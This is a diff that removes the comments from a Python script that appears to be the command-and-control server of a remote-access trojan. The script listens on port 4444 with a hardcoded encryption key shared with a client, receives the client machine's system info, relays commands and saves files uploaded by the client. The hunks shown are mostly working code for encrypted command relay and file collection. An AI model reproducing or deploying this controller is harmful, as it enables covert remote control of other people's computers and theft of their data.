@@ -3,16 +3,13 @@ from cryptography.fernet import Fernet
 import json
 import os
 
-# === Configuration ===
 CONFIG = {
     'HOST': '0.0.0.0',
     'PORT': 4444,
     'BUFFER_SIZE': 4096,
-    'ENCRYPTION_KEY': b'HCQhBzNRT2YlkwusAN9sh7zU97ejoRP8ucVksyTj7Uo='  # must match client
+    'ENCRYPTION_KEY': b'HCQhBzNRT2YlkwusAN9sh7zU97ejoRP8ucVksyTj7Uo='
 }
 
-
-# === Crypto Handler ===
 class CryptoHandler:
     def __init__(self, key):
         self.cipher = Fernet(key)
@@ -27,8 +24,6 @@ class CryptoHandler:
             data = data.encode()
         return self.cipher.decrypt(data).decode(errors='ignore')
 
-
-# === Main Server Loop ===
 def run_server():
     with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as server:
         server.bind((CONFIG['HOST'], CONFIG['PORT']))
@@ -41,7 +36,6 @@ def run_server():
         crypto = CryptoHandler(CONFIG['ENCRYPTION_KEY'])
 
         try:
-            # Receive system info
             sysinfo_encrypted = client_socket.recv(CONFIG['BUFFER_SIZE'])
             sysinfo = crypto.decrypt(sysinfo_encrypted)
             try:
@@ -64,7 +58,6 @@ def run_server():
                     print("[*] Disconnecting.")
                     break
 
-                # === FILE HANDLING ===
                 response = client_socket.recv(CONFIG['BUFFER_SIZE'])
 
                 if response.startswith(b"FILE:"):
@@ -85,9 +78,8 @@ def run_server():
                         print(f"[✓] File saved: {filename}")
                     except Exception as e:
                         print(f"[!] File receive error: {e}")
-                    continue  # skip decryption after file transfer
+                    continue
 
-                # === TEXT RESPONSE ===
                 try:
                     decrypted = crypto.decrypt(response)
                     print(decrypted)
@@ -100,7 +92,5 @@ def run_server():
             client_socket.close()
             print("[*] Connection closed.")
 
-
-# === Start ===
 if __name__ == "__main__":
     run_server()
